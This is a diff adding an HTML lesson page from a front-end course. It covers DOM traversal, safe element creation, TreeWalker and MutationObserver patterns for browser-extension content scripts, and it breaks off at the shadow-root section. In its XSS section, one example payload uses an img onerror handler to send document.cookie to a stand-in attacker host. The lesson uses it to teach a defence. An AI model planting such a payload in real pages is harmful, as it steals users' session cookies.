@@ -1,0 +1,526 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="robots" content="noindex"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>14 · DOM traversal, manipulation and MutationObserver</title><link rel="stylesheet" href="../assets/style.css"><script src="../assets/theme.js"></script></head>
+<body><main class="wide">
+<p class="kicker"><span class="crumbs"><a href="../reference/syllabus.html">Course map</a> · <a href="../reference/syllabus.html#browser-and-platform">Part 2: Browser and platform</a> · Lesson 14</span><!--/crumbs--> · topics d1 (traversal and manipulation), d2 (MutationObserver), d9 (detecting added elements)</p>
+<h1>DOM traversal, manipulation and MutationObserver</h1>
+<p><strong>Today's win:</strong> given a page you do not own, you can find elements robustly, change the page without opening an XSS hole, and react to content that appears later, without freezing the page or looping on your own changes.</p>
+<p class="muted">Time: about 40 minutes. Primary source: <a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationObserver/observe">MDN: MutationObserver.observe()</a>. Cheat sheet: <a href="../reference/dom-internals.html">DOM internals reference</a>.</p>
+<p class="note">Examples are written content-script style (a content script is code a browser extension adds to someone else's page): you did not render the markup, you cannot assume it is stable, and the framework on the page may replace whole subtrees at any time. Where content scripts run is covered later, in <a href="0051-extensions-content-scripts-worlds-iframes.html">lesson <span data-ln="0051">53</span></a>.</p>
+
+<h2 id="vocab"><span class="secno">1. </span>Vocabulary (the words interviewers listen for)</h2>
+<dl class="vocab">
+<dt>Node vs Element</dt><dd>Everything in the tree is a <code>Node</code> (elements, text, comments, the document); an <code>Element</code> is one kind of node. <code>childNodes</code> returns all child nodes, <code>children</code> only child elements (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Node">MDN: Node</a>).</dd>
+<dt>Live vs static collection</dt><dd>A live collection reflects later DOM changes; a static one is a snapshot. <code>getElementsBy…</code> (<code>HTMLCollection</code>) and <code>childNodes</code> are live; <code>querySelectorAll</code> returns a static <code>NodeList</code> (<a href="https://developer.mozilla.org/en-US/docs/Web/API/NodeList">MDN: NodeList</a>, <a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLCollection">HTMLCollection</a>).</dd>
+<dt>TreeWalker</dt><dd>A cursor over a subtree with a node-type mask and an optional filter (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Document/createTreeWalker">MDN: createTreeWalker</a>).</dd>
+<dt>DocumentFragment</dt><dd>A parentless container. Appending it moves its children into the target, not the fragment itself (<a href="https://developer.mozilla.org/en-US/docs/Web/API/DocumentFragment">MDN</a>).</dd>
+<dt>DOM XSS sink</dt><dd>An API that parses a string as markup or code (<code>innerHTML</code>, <code>insertAdjacentHTML</code>, …). Untrusted input reaching a sink is DOM-based XSS (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Element/innerHTML">MDN: innerHTML, security considerations</a>).</dd>
+<dt>MutationRecord</dt><dd>One description of one change: <code>type</code> (<code>childList</code>, <code>attributes</code>, <code>characterData</code>), <code>target</code>, <code>addedNodes</code>, <code>removedNodes</code>, <code>attributeName</code>, <code>oldValue</code>, siblings (<a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationRecord">MDN</a>).</dd>
+<dt>Mutation observer microtask</dt><dd>The single microtask queued at the first observed change; it delivers all records collected by then in one callback per observer (<a href="https://dom.spec.whatwg.org/#mutation-observers">DOM spec</a>).</dd>
+</dl>
+<p class="note"><strong>Reminder:</strong> a <strong>microtask</strong> runs right after the current code, before the next paint (<a href="0001-event-loop.html#queues">lesson <span data-ln="0001">7</span></a>); <strong>XSS</strong> is someone else's text running as code on a page (covered later in <a href="0013-frontend-security.html#xss">lesson <span data-ln="0013">18</span></a>).</p>
+
+<div class="plain"><p>The <strong>DOM</strong> is the page as a tree of objects. Every item in the tree is a <strong>node</strong>: tags, the text between them, even comments. An <strong>element</strong> is the kind of node that comes from a tag. That is why "give me the children" has two answers: all nodes, or only elements.</p></div>
+<h3 id="node-tree">Nodes and elements, drawn</h3>
+<pre><code>&lt;ul&gt;
+  &lt;li&gt;a &lt;b&gt;b&lt;/b&gt;&lt;/li&gt;
+  &lt;!-- c --&gt;
+&lt;/ul&gt;</code></pre>
+<figure>
+<div style="overflow-x:auto"><svg style="display:block;min-width:600px" viewBox="0 0 760 230" width="100%" role="img" aria-label="Tree under a ul: five child nodes, namely whitespace text, li element, whitespace text, comment and whitespace text. Only li is an element, so children has length one while childNodes has length five.">
+<rect x="340" y="10" width="80" height="34" rx="7" style="fill:var(--code-bg);stroke:var(--accent)" stroke-width="1.5"/>
+<text x="380" y="32" font-size="13" text-anchor="middle" style="fill:var(--fg)">ul</text>
+<rect x="20" y="90" width="130" height="40" rx="7" style="fill:var(--code-bg);stroke:var(--rule)" stroke-width="1.5" stroke-dasharray="5 4"/>
+<text x="85" y="108" font-size="13" text-anchor="middle" style="fill:var(--muted)">#text</text>
+<text x="85" y="123" font-size="11" text-anchor="middle" style="fill:var(--muted)">newline, spaces</text>
+<rect x="170" y="90" width="110" height="40" rx="7" style="fill:var(--code-bg);stroke:var(--ok)" stroke-width="1.5"/>
+<text x="225" y="115" font-size="13" text-anchor="middle" style="fill:var(--fg)">li element</text>
+<rect x="300" y="90" width="130" height="40" rx="7" style="fill:var(--code-bg);stroke:var(--rule)" stroke-width="1.5" stroke-dasharray="5 4"/>
+<text x="365" y="108" font-size="13" text-anchor="middle" style="fill:var(--muted)">#text</text>
+<text x="365" y="123" font-size="11" text-anchor="middle" style="fill:var(--muted)">newline, spaces</text>
+<rect x="450" y="90" width="130" height="40" rx="7" style="fill:var(--code-bg);stroke:var(--rule)" stroke-width="1.5" stroke-dasharray="5 4"/>
+<text x="515" y="115" font-size="13" text-anchor="middle" style="fill:var(--muted)">#comment</text>
+<rect x="600" y="90" width="130" height="40" rx="7" style="fill:var(--code-bg);stroke:var(--rule)" stroke-width="1.5" stroke-dasharray="5 4"/>
+<text x="665" y="108" font-size="13" text-anchor="middle" style="fill:var(--muted)">#text</text>
+<text x="665" y="123" font-size="11" text-anchor="middle" style="fill:var(--muted)">newline</text>
+<path d="M350,44 L85,90" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<path d="M365,44 L225,90" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<path d="M380,44 V90" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<path d="M395,44 L515,90" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<path d="M410,44 L665,90" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<rect x="100" y="170" width="100" height="34" rx="7" style="fill:var(--code-bg);stroke:var(--rule)" stroke-width="1.5" stroke-dasharray="5 4"/>
+<text x="150" y="192" font-size="13" text-anchor="middle" style="fill:var(--muted)">#text "a "</text>
+<rect x="250" y="170" width="100" height="34" rx="7" style="fill:var(--code-bg);stroke:var(--ok)" stroke-width="1.5"/>
+<text x="300" y="192" font-size="13" text-anchor="middle" style="fill:var(--fg)">b element</text>
+<path d="M215,130 L160,170" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<path d="M235,130 L295,170" style="fill:none;stroke:var(--muted)" stroke-width="2"/>
+<text x="470" y="185" font-size="13" text-anchor="start" style="fill:var(--fg)">childNodes.length = 5</text>
+<text x="470" y="207" font-size="13" text-anchor="start" style="fill:var(--ok)">children.length = 1  (the li)</text>
+</svg></div>
+<figcaption>Whitespace in the source becomes text nodes. That is why <code>firstChild</code> is often a blank string while <code>firstElementChild</code> is the element you wanted. Checked in Chrome 158.</figcaption>
+</figure>
+<h2 id="model"><span class="secno">2. </span>The model in one picture</h2>
+<figure>
+<div style="overflow-x:auto"><svg style="display:block;min-width:600px" viewBox="0 0 760 210" width="100%" role="img" aria-label="Timeline: synchronous DOM changes append records to the observer queue; one microtask later the callback receives all records; after that the browser may render.">
+  <defs><marker id="mo-ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0L10,5L0,10z" style="fill:var(--muted)"/></marker></defs>
+  <g style="fill:var(--code-bg);stroke:var(--rule)" stroke-width="1.5">
+    <rect x="10" y="40" width="260" height="110" rx="10"/>
+    <rect x="320" y="40" width="240" height="110" rx="10"/>
+    <rect x="610" y="40" width="140" height="110" rx="10"/>
+  </g>
+  <g style="fill:var(--fg)" font-size="14" font-weight="700" text-anchor="middle">
+    <text x="140" y="65">Current task</text><text x="440" y="65">Microtask checkpoint</text><text x="680" y="65">Rendering</text>
+  </g>
+  <g style="fill:var(--muted)" font-size="13" text-anchor="middle">
+    <text x="140" y="90">append() → record 1</text><text x="140" y="110">(microtask queued once)</text><text x="140" y="130">append() → record 2</text>
+    <text x="440" y="95">earlier microtasks</text><text x="440" y="117">callback([r1, r2])</text><text x="440" y="139">later microtasks</text>
+    <text x="680" y="100">style, layout,</text><text x="680" y="120">paint</text>
+  </g>
+  <g style="stroke:var(--muted)" stroke-width="2" fill="none" marker-end="url(#mo-ar)"><path d="M270,95H316"/><path d="M560,95H606"/></g>
+  <text x="380" y="185" text-anchor="middle" font-size="12" style="fill:var(--muted)">Delivery is after the mutating code finishes, but before the browser can paint.</text>
+</svg></div>
+<figcaption>MutationObserver is asynchronous and batched, yet runs before the next frame: you can adjust newly inserted content before the user sees it (<a href="0001-event-loop.html">lesson <span data-ln="0001">7</span></a>).</figcaption>
+</figure>
+
+<h2 id="traverse"><span class="secno">3. </span>Traversal</h2>
+<details class="ask example"><summary>matches tests one node, closest also climbs</summary><pre><code>// &lt;div class="card"&gt;&lt;button&gt;Pay&lt;/button&gt;&lt;/div&gt;
+button.matches('.card');              // false
+button.closest('.card');              // the div
+button.closest('button') === button;  // true: it starts with itself</code></pre></details>
+<table>
+<tr><th>Need</th><th>API</th><th>Gotcha</th></tr>
+<tr><td>Parent</td><td><code>parentElement</code>, <code>parentNode</code></td><td>For <code>&lt;html&gt;</code>, <code>parentNode</code> is the document and <code>parentElement</code> is <code>null</code>.</td></tr>
+<tr><td>Children</td><td><code>children</code>, <code>firstElementChild</code></td><td><code>childNodes</code> / <code>firstChild</code> include whitespace text and comments.</td></tr>
+<tr><td>Siblings</td><td><code>nextElementSibling</code>, <code>previousElementSibling</code></td><td><code>nextSibling</code> is often a text node.</td></tr>
+<tr><td>Nearest ancestor</td><td><code>el.closest(sel)</code></td><td>Tests <code>el</code> itself first; does not climb out of a shadow root (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Element/closest">MDN</a>).</td></tr>
+<tr><td>Does it match?</td><td><code>el.matches(sel)</code></td><td>Throws <code>SyntaxError</code> on an invalid selector (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Element/matches">MDN</a>).</td></tr>
+<tr><td>Descendants</td><td><code>querySelector(All)</code></td><td>Excludes the context node; does not enter shadow roots (<a href="0048-shadow-dom-forms-native-overrides.html#shadow">lesson <span data-ln="0048">15</span></a>).</td></tr>
+<tr><td>Text nodes, custom filters</td><td><code>TreeWalker</code></td><td>Also stays out of shadow roots.</td></tr>
+</table>
+
+<div class="plain"><p>A <strong>live</strong> collection is a window onto the DOM: look again and it shows the current state. A <strong>static</strong> one is a photograph taken at the moment of the call.</p></div>
+<table>
+<tr><th>Lookup</th><th>Returns</th><th>Live?</th><th>Use when</th></tr>
+<tr><td><code>getElementById</code></td><td>Element or <code>null</code></td><td>n/a</td><td>You have a unique id</td></tr>
+<tr><td><code>querySelector</code></td><td>First match or <code>null</code></td><td>n/a</td><td>Any CSS selector, one result</td></tr>
+<tr><td><code>querySelectorAll</code></td><td><code>NodeList</code></td><td>No</td><td>You will loop and maybe mutate</td></tr>
+<tr><td><code>getElementsByClassName</code> / <code>TagName</code></td><td><code>HTMLCollection</code></td><td>Yes</td><td>You want it to track changes</td></tr>
+</table>
+<details class="ask"><summary>An attribute and a property: what is the difference?</summary><p>The attribute is what is written in the markup (<code>getAttribute</code>); the property is the current value on the JavaScript object. For many they mirror each other; for an input they do not: after the user types, or after <code>input.value = 'b'</code>, the property is <code>b</code> and <code>getAttribute('value')</code> is still the original. That is also why a <code>MutationObserver</code> cannot see typing.</p></details>
+<details class="ask example"><summary>attribute and property drift apart</summary><pre><code>// &lt;input id="i" value="a"&gt;
+i.value = 'b';
+i.value;                   // "b": property, the current value
+i.getAttribute('value');   // "a": attribute, what the markup says</code></pre></details>
+<details class="ask"><summary><code>closest</code> or a loop over <code>parentElement</code>?</summary><code>closest</code> for any selector test: it includes the element itself and reads clearly. A loop only when the condition is not expressible as a selector, or when you must climb out of shadow trees (go to <code>getRootNode().host</code>, see <a href="0048-shadow-dom-forms-native-overrides.html#shadow">lesson <span data-ln="0048">15</span></a>).</details>
+<h2 id="tiers"><span class="secno">4. </span>Code, from trivial to advanced</h2>
+<h3><span class="tier t1">Trivial</span>Find, climb, verify</h3>
+<pre><code>const _field = document.querySelector&lt;HTMLInputElement&gt;('input[autocomplete="cc-number"]');
+const _form = _field?.closest('form') ?? null;       // null-check everything: not your markup
+const _label = _field?.labels?.[0]?.textContent?.trim();
+
+document.querySelectorAll('a[href^="http:"]').forEach((a) =&gt; a.classList.add('x-insecure')); // static NodeList has forEach
+const _rows = Array.from(document.getElementsByTagName('tr'));  // copy a live collection before mutating</code></pre>
+<p>Removing items while iterating a live collection skips elements, because indexes shift under you. Snapshot first with <code>Array.from</code>, or loop backwards.</p>
+<details class="ask example"><summary>removing from a live collection skips one</summary><pre><code>// three &lt;li class="x"&gt;
+const live = document.getElementsByClassName('x');
+for (let i = 0; i &lt; live.length; i++) live[i].remove();
+live.length;   // 1: the middle item moved to index 0 and was never visited</code></pre></details>
+
+<h3><span class="tier t2">Intermediate</span>Create and insert without parsing strings</h3>
+<div class="plain"><p>Building with <code>createElement</code> gives the browser finished objects. Building with a string makes the browser <em>parse</em> it, and a parser cannot tell your markup from someone else's. <strong>XSS</strong> (cross-site scripting) is attacker text being run as code.</p></div>
+<pre><code>function badge(text: string): HTMLSpanElement {
+  const _el = document.createElement('span');
+  _el.className = 'x-badge';
+  _el.textContent = text;                 // text stays text: &lt;img onerror&gt; is shown, not executed
+  return _el;
+}
+
+iban.after(badge(payeeName));             // also: before, prepend, append, replaceWith, remove
+
+const _fragment = document.createDocumentFragment();
+for (const tx of transactions) _fragment.append(row(tx));
+tbody.append(_fragment);                  // one insertion, one childList record
+
+const _template = document.createElement('template');
+_template.innerHTML = `&lt;div class="x-card"&gt;&lt;strong&gt;&lt;/strong&gt;&lt;p&gt;&lt;/p&gt;&lt;/div&gt;`; // constant markup only
+const _card = _template.content.firstElementChild!.cloneNode(true) as HTMLElement;
+_card.querySelector('strong')!.textContent = userSuppliedTitle;       // data goes in as text</code></pre>
+<ul>
+<li>Appending a node that is already in the document <em>moves</em> it (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Node/appendChild">MDN</a>).</li>
+<li><code>append</code> accepts several nodes and strings (strings become text nodes); <code>appendChild</code> takes one node and returns it (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Element/append">MDN: append</a>).</li>
+<li><code>cloneNode(true)</code> copies attributes and descendants, not listeners added with <code>addEventListener</code> (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Node/cloneNode">MDN</a>).</li>
+<li><code>&lt;template&gt;</code> content is inert: scripts do not run and images do not load until you clone it into the document (<a href="https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Elements/template">MDN</a>).</li>
+</ul>
+<details class="ask example"><summary>appending an existing node moves it</summary><pre><code>const item = listA.firstElementChild;
+listB.append(item);
+listA.contains(item);              // false: moved, not copied
+listB.lastElementChild === item;   // true</code></pre></details>
+<details class="ask"><summary>Is one insertion with a <code>DocumentFragment</code> much faster than many appends?</summary><p>Usually only modestly: the browser does not lay out between appends unless you read geometry (<a href="0010-rendering-pipeline.html#tiers">lesson <span data-ln="0010">11</span></a>). The clear wins are fewer mutation records, no half-built list being observed, and tidy code. Measure before claiming a speed-up.</p></details>
+<h3 id="xss"><span class="tier t2">Intermediate</span><code>textContent</code> vs <code>innerHTML</code></h3>
+<p class="note"><strong>Reminder:</strong> <strong>sanitise</strong> means remove the dangerous parts of HTML and keep the rest; <strong>CSP</strong> and Trusted Types are browser-enforced limits on what may run (covered later in <a href="0013-frontend-security.html#csp">lesson <span data-ln="0013">18</span></a>).</p>
+<pre><code>const _name = '&lt;img src=x onerror="fetch(\'//evil.example?c=\' + document.cookie)"&gt;';
+
+el.innerHTML = _name;     // XSS: the handler runs (inserted &lt;script&gt; tags do not, which is not protection)
+el.textContent = _name;   // safe: renders the characters</code></pre>
+<p>In an extension this is worse than on your own site: page text is attacker-controlled input, and your script may hold privileges the page does not. Never interpolate scraped text into markup. If you must render HTML, sanitise it; pages with a Trusted Types CSP reject raw strings at these sinks (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API">MDN: Trusted Types</a>, <a href="0013-frontend-security.html">lesson <span data-ln="0013">18</span></a>). Note also that <code>innerHTML +=</code> re-parses the whole element, destroying the page's listeners and input state.</p>
+
+<details class="ask"><summary><code>textContent</code> or <code>innerText</code>?</summary><code>textContent</code> returns every text node, including hidden ones and the contents of <code>script</code>. <code>innerText</code> returns roughly what is rendered, so it needs up-to-date layout and can force it (<a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLElement/innerText">MDN: innerText</a>). Default to <code>textContent</code>.</details>
+<details class="ask example"><summary>hidden text</summary><pre><code>// &lt;div id="d"&gt;Pay &lt;span style="display: none"&gt;secret&lt;/span&gt; now&lt;/div&gt;
+d.textContent;   // "Pay secret now"
+d.innerText;     // "Pay now"</code></pre></details>
+<h3><span class="tier t3">Advanced</span>TreeWalker: decorate text without breaking the page</h3>
+<div class="plain"><p>A <strong>TreeWalker</strong> is a cursor you step through the tree with <code>nextNode()</code>. You tell it which node types you want and may give it a filter: <em>accept</em> (give me this one), <em>skip</em> (not this one, but look inside), <em>reject</em> (not this one and nothing inside).</p></div>
+<pre><code>const _IBAN = /\b[A-Z]{2}\d{2}[A-Z0-9]{11,30}\b/;
+
+function textNodesWithIban(root: Node): Text[] {
+  const _walker = document.createTreeWalker(root, NodeFilter.SHOW_TEXT, {
+    acceptNode: (node) =&gt;
+      node.parentElement?.closest('script, style, textarea, [contenteditable], .x-iban')
+        ? NodeFilter.FILTER_REJECT
+        : _IBAN.test(node.nodeValue!) ? NodeFilter.FILTER_ACCEPT : NodeFilter.FILTER_SKIP,
+  });
+  const _found: Text[] = [];
+  while (_walker.nextNode()) _found.push(_walker.currentNode as Text);
+  return _found;                         // collect first, mutate afterwards
+}</code></pre>
+<p>Splitting a text node that React or Angular owns can break its next update. Prefer adding a sibling badge or an overlay over rewriting the framework's own nodes.</p>
+
+<h2 id="mo"><span class="secno">5. </span>MutationObserver</h2>
+<p class="note"><strong>Reminder:</strong> the <code>observe</code> examples lean on tasks against microtasks: a <code>setTimeout</code> callback is a task and always runs after the pending microtasks (<a href="0001-event-loop.html#queues">lesson <span data-ln="0001">7</span></a>).</p>
+<div class="plain"><p>A <strong>MutationObserver</strong> is a subscription to "the tree changed". It does not call you at the moment of each change. It writes each change down as a <strong>record</strong>, and hands you the list once your current code has finished, before the screen is redrawn.</p></div>
+<table>
+<tr><th>Option</th><th>Reports</th><th>Note</th></tr>
+<tr><td><code>childList</code></td><td>Children added or removed</td><td>At least one of <code>childList</code>, <code>attributes</code>, <code>characterData</code> is required, else <code>TypeError</code>.</td></tr>
+<tr><td><code>subtree</code></td><td>Extends the others to all descendants</td><td>Light tree only: changes inside shadow roots are not reported.</td></tr>
+<tr><td><code>attributes</code></td><td>Attribute writes, even with the same value</td><td>Implied by <code>attributeFilter</code> or <code>attributeOldValue</code>.</td></tr>
+<tr><td><code>attributeFilter</code></td><td>Only the listed attributes</td><td>The cheapest way to cut noise.</td></tr>
+<tr><td><code>characterData</code></td><td>Text node data changes</td><td>Usually needs <code>subtree</code>. Replacing <code>textContent</code> of an element is a <code>childList</code> change.</td></tr>
+<tr><td><code>…OldValue</code></td><td>Previous value in <code>oldValue</code></td><td>Off by default.</td></tr>
+</table>
+<details class="ask example"><summary>which record a text change produces</summary><pre><code>// &lt;p id="p"&gt;old&lt;/p&gt;
+observer.observe(p, { childList: true, characterData: true, subtree: true });
+p.firstChild.data = 'hi';   // record type "characterData": same text node, new data
+p.textContent = 'hello';    // record type "childList": text node replaced</code></pre></details>
+<p>Sources: <a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationObserver/observe">MDN: observe()</a>, <a href="https://dom.spec.whatwg.org/#interface-mutationobserver">DOM spec</a>. Three behaviours worth quoting:</p>
+<ul>
+<li>Calling <code>observe()</code> again on the same node with the same observer <strong>replaces</strong> its options; it does not add a second registration (<a href="https://dom.spec.whatwg.org/#dom-mutationobserver-observe">spec</a>).</li>
+<li><code>disconnect()</code> discards undelivered records; <code>takeRecords()</code> returns them and empties the queue (<a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationObserver/disconnect">disconnect</a>, <a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationObserver/takeRecords">takeRecords</a>).</li>
+<li>Properties are not attributes: typing into an input, or setting <code>input.value</code>, produces no record. Use <code>input</code>/<code>change</code> events for that.</li>
+</ul>
+
+<h3><span class="tier t1">Trivial</span>Observe and clean up</h3>
+<pre><code>const _observer = new MutationObserver((records) =&gt; {
+  for (const record of records) console.log(record.type, record.addedNodes, record.removedNodes);
+});
+_observer.observe(document.documentElement, { childList: true, subtree: true });
+// later: const pending = _observer.takeRecords(); _observer.disconnect();</code></pre>
+<p>Observe <code>document.documentElement</code> rather than <code>body</code>: a script running at <code>document_start</code> may have no <code>body</code> yet, and some apps replace <code>body</code> wholesale.</p>
+
+<details class="ask"><summary>Why did browsers replace Mutation Events?</summary><p>The old events (<code>DOMNodeInserted</code> and friends) fired synchronously in the middle of the mutation, once per change, and bubbled. They were slow and re-entrant. Observers batch records and deliver them afterwards. Mutation Events have been removed from current Chrome (<a href="https://developer.chrome.com/blog/mutation-events-deprecation">Chrome: deprecation</a>).</p></details>
+<div class="demo-box">
+<p>Press the buttons and watch the batched records.</p>
+<p><button type="button" id="mo-add">Append 3 rows</button> <button type="button" id="mo-attr">Toggle attribute</button> <button type="button" id="mo-input">Set input.value</button></p>
+<input id="mo-field" aria-label="Demo field">
+<ul id="mo-target"></ul>
+<pre id="mo-log">callback log:</pre>
+</div>
+
+<h3 id="detect"><span class="tier t2">Intermediate</span>Detect dynamically added elements (d9)</h3>
+<p class="note"><strong>Reminder:</strong> a <code>WeakSet</code> remembers objects without keeping them alive (<a href="0006-copying-equality-immutability.html#collections">lesson <span data-ln="0006">6</span></a>); an <code>AbortSignal</code> is the "stop now" flag from an <code>AbortController</code> (<a href="0009-dom-events.html#tiers">lesson <span data-ln="0009">13</span></a>).</p>
+<p><code>addedNodes</code> holds only the <strong>top node</strong> of each inserted subtree. If a framework inserts a whole <code>&lt;div&gt;</code> containing a form, you must test the node <em>and</em> search inside it.</p>
+<pre><code>const _seen = new WeakSet&lt;Element&gt;();   // private and leak-free; a data- attribute is visible to the page
+
+function watch(selector: string, onFound: (el: Element) =&gt; void, signal: AbortSignal): void {
+  if (signal.aborted) return;
+  const _handle = (el: Element) =&gt; {
+    if (!_seen.has(el)) { _seen.add(el); onFound(el); }
+  };
+  const _scan = (root: Element) =&gt; {
+    if (root.matches(selector)) _handle(root);
+    root.querySelectorAll(selector).forEach(_handle);
+  };
+  const _observer = new MutationObserver((records) =&gt; {
+    for (const { addedNodes } of records)
+      for (const node of addedNodes)
+        if (node instanceof Element &amp;&amp; node.isConnected) _scan(node); // may be gone already
+  });
+  _observer.observe(document.documentElement, { childList: true, subtree: true });
+  _scan(document.documentElement);        // observe first, then scan what already exists
+  signal.addEventListener('abort', () =&gt; _observer.disconnect(), { once: true });
+}</code></pre>
+<p>One <code>_seen</code> set per watcher if you run several. A moved node appears as removed and added again, which is why idempotency matters. If <code>selector</code> depends on ancestors or attributes, an element can start matching without being inserted: watch <code>attributes</code> too.</p>
+
+<p><strong>Worked trace</strong> for <code>watch('form.pay', …)</code> when a framework inserts <code>div &gt; section &gt; form.pay</code> in one go:</p>
+<table>
+<tr><th>Step</th><th>What happens</th><th>Form found?</th></tr>
+<tr><td>1</td><td>The page builds the subtree while detached</td><td>Not observed yet</td></tr>
+<tr><td>2</td><td><code>body.append(div)</code>: one record, <code>addedNodes = [div]</code></td><td></td></tr>
+<tr><td>3</td><td>Callback: <code>div.matches('form.pay')</code></td><td>No</td></tr>
+<tr><td>4</td><td><code>div.querySelectorAll('form.pay')</code></td><td>Yes: <code>onFound</code> runs once</td></tr>
+<tr><td>5</td><td>The framework later moves the <code>div</code>: it appears in <code>addedNodes</code> again</td><td><code>_seen</code> blocks a second call</td></tr>
+</table>
+<details class="ask"><summary>Why observe first and scan second?</summary><p>If you scan first, an element inserted between the scan and <code>observe()</code> could be missed in code with an <code>await</code> in between. Observing first can only find something twice, and <code>_seen</code> makes that harmless.</p></details>
+<h3 id="wait"><span class="tier t3">Advanced</span><code>waitForElement</code> with AbortSignal</h3>
+<p class="note"><strong>Reminder:</strong> a <strong>promise</strong> is a value that arrives later and <code>await</code> pauses the function until it does (<a href="0002-promises-async-await.html#model">lesson <span data-ln="0002">8</span></a>).</p>
+<details class="ask example"><summary>using it</summary><pre><code>const button = await waitForElement('#pay', { signal: AbortSignal.timeout(5000) });
+button.focus();   // runs once #pay exists; after 5 s without it, the await throws</code></pre></details>
+<pre><code>function waitForElement&lt;T extends Element&gt;(
+  selector: string,
+  { root = document.documentElement, signal }: { root?: Element | ShadowRoot; signal?: AbortSignal } = {},
+): Promise&lt;T&gt; {
+  return new Promise&lt;T&gt;((resolve, reject) =&gt; {
+    signal?.throwIfAborted();                       // throwing in the executor rejects
+    const _existing = root.querySelector&lt;T&gt;(selector);
+    if (_existing) return resolve(_existing);
+
+    const _cleanup = () =&gt; {
+      _observer.disconnect();
+      signal?.removeEventListener('abort', _onAbort);
+    };
+    const _onAbort = () =&gt; { _cleanup(); reject(signal!.reason); };
+    const _observer = new MutationObserver(() =&gt; {
+      const _el = root.querySelector&lt;T&gt;(selector);
+      if (_el) { _cleanup(); resolve(_el); }
+    });
+    _observer.observe(root, { childList: true, subtree: true, attributes: true });
+    signal?.addEventListener('abort', _onAbort, { once: true });
+  });
+}
+
+const _pay = await waitForElement&lt;HTMLButtonElement&gt;('#pay', { signal: AbortSignal.timeout(10_000) });</code></pre>
+<p>Never ship it without a way out: an element that never appears leaves a live observer and a pending promise. <a href="https://developer.mozilla.org/en-US/docs/Web/API/AbortSignal/timeout_static"><code>AbortSignal.timeout()</code></a> covers the deadline; <a href="https://developer.mozilla.org/en-US/docs/Web/API/AbortSignal/any_static"><code>AbortSignal.any()</code></a> combines it with your teardown signal.</p>
+
+<details class="ask"><summary>Why does <code>waitForElement</code> observe <code>attributes</code> too?</summary><p>Because a selector can start to match without any insertion: a class is added or <code>hidden</code> is removed. Without <code>attributes: true</code> the promise would hang.</p></details>
+<h3 id="loop"><span class="tier t3">Advanced</span>Do not trigger yourself; batch on busy pages</h3>
+<div class="plain"><p>If your callback changes the page it watches, the change creates a new record, which calls the callback again. Each round is a microtask, and microtasks run before the browser can paint or handle input, so an endless round freezes the tab.</p></div>
+<pre><code>const _pending = new Set&lt;Element&gt;();
+let flushQueued = false;
+
+const _observer = new MutationObserver((records) =&gt; {
+  for (const record of records)
+    for (const node of record.addedNodes)
+      if (node instanceof Element &amp;&amp; !node.closest('[data-x-ui]')) _pending.add(node); // skip our own UI
+  if (_pending.size &amp;&amp; !flushQueued) {
+    flushQueued = true;
+    setTimeout(flush, 100);               // coalesce bursts; rAF also works but pauses in hidden tabs
+  }
+});
+
+function flush(): void {
+  flushQueued = false;
+  _observer.disconnect();                 // our writes below are not recorded
+  for (const el of _pending) if (el.isConnected) decorate(el);
+  _pending.clear();
+  _observer.observe(document.documentElement, { childList: true, subtree: true });
+}</code></pre>
+<p>Why this is safe: JavaScript is single-threaded and <code>flush</code> runs from a timer, after earlier records were delivered, so no page mutation is lost between <code>disconnect()</code> and <code>observe()</code>. If you disconnect at any other moment, call <code>takeRecords()</code> first. Other guards: make <code>decorate</code> idempotent, use <code>attributeFilter</code> that excludes attributes you write, and observe the narrowest root you can.</p>
+<p>A self-triggering observer is a <strong>microtask loop</strong>: it can freeze the tab, exactly like a promise that re-queues itself (<a href="0001-event-loop.html#tiers">lesson <span data-ln="0001">7</span></a>).</p>
+
+<h2 id="alternatives"><span class="secno">6. </span>Choosing the right detector</h2>
+<p class="note"><strong>Reminder:</strong> <strong>delegation</strong> is one listener on a parent that serves all its children (<a href="0009-dom-events.html#delegation">lesson <span data-ln="0009">13</span></a>).</p>
+<table>
+<tr><th>Goal</th><th>Use</th><th>Why</th></tr>
+<tr><td>React to clicks or typing on elements added later</td><td><a href="0009-dom-events.html#tiers">Event delegation</a></td><td>No observation at all: the event tells you about the element.</td></tr>
+<tr><td>Modify elements as soon as they exist</td><td><code>MutationObserver</code></td><td>Fires before paint.</td></tr>
+<tr><td>Act when an element becomes visible</td><td><a href="https://developer.mozilla.org/en-US/docs/Web/API/Intersection_Observer_API"><code>IntersectionObserver</code></a></td><td>Insertion says nothing about visibility; defer expensive work until seen.</td></tr>
+<tr><td>React to size changes</td><td><a href="https://developer.mozilla.org/en-US/docs/Web/API/ResizeObserver"><code>ResizeObserver</code></a></td><td>Delivered after layout, no forced reflow (<a href="0010-rendering-pipeline.html">lesson <span data-ln="0010">11</span></a>).</td></tr>
+<tr><td>Detect SPA navigation</td><td><a href="https://developer.mozilla.org/en-US/docs/Web/API/Navigation_API">Navigation API</a></td><td>See below.</td></tr>
+</table>
+
+<h3 id="shadow"><span class="tier t3">Advanced</span>Shadow roots are invisible to <code>subtree</code></h3>
